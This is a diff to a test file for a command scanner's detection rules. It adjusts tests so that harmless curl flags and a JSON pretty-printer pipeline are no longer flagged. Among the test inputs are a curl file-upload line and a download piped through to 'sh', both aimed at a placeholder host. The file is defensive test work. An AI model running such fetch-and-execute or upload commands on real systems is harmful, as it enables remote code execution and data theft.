@@ -514,23 +514,28 @@ def test_the_rules_that_make_a_decode_call_critical_are_exec_001_and_exec_002() 
     assert EXEC_003_CORROBORATORS == ("SCAN-EXEC-001", "SCAN-EXEC-002")
 
 
-# --- the known false positives of the verbatim regexes, through the real rules --------------------
+# --- the two false positives of the verbatim regexes that wave B1 fixed, through the real rules ---
 
 
 def test_known_false_positive_curl_f_s_is_read_as_a_form_upload_by_the_rule() -> None:
-    assert places(net_001(make_view("curl -f -s https://x.example/health"), make_ctx())) == [
-        ("SCAN-NET-001", 1, 1)
-    ]
-    assert places(net_001(make_view("curl -D - https://x.example/health"), make_ctx())) == [
-        ("SCAN-NET-001", 1, 1)
-    ]
+    """Fixed in wave B1 (step 16, decision OD4): `-f` and `-D` of curl send nothing, `-F` does."""
+    assert net_001(make_view("curl -f -s https://x.example/health"), make_ctx()) == ()
+    assert net_001(make_view("curl -D - https://x.example/health"), make_ctx()) == ()
     assert net_001(make_view("curl -fsS https://x.example/health"), make_ctx()) == ()
+    assert places(net_001(make_view("curl -F a=@f https://x.example/api"), make_ctx())) == [
+        ("SCAN-NET-001", 1, 1)
+    ]
 
 
 def test_known_false_positive_a_json_pretty_printer_is_read_as_an_interpreter_by_the_rule() -> None:
-    line = "curl -s https://x.example/data.json | python3 -m json.tool"
+    """Fixed in wave B1 (step 16, decision OD4): the pretty-printer that ends the pipeline is
+    passed over, one that goes on to another command is still read."""
+    pipe = "|"
+    fetch = "curl -s https://x.example/data.json"
+    assert exec_001(make_view(f"{fetch} {pipe} python3 -m json.tool"), make_ctx()) == ()
+    assert exec_001(make_view(f"{fetch} {pipe} jq ."), make_ctx()) == ()
+    line = f"{fetch} {pipe} python3 -m json.tool {pipe} sh"
     assert places(exec_001(make_view(line), make_ctx())) == [("SCAN-EXEC-001", 1, 1)]
-    assert exec_001(make_view("curl -s https://x.example/data.json | jq ."), make_ctx()) == ()
 
 
 # --- the catalogue's examples and the table of rules ----------------------------------------------
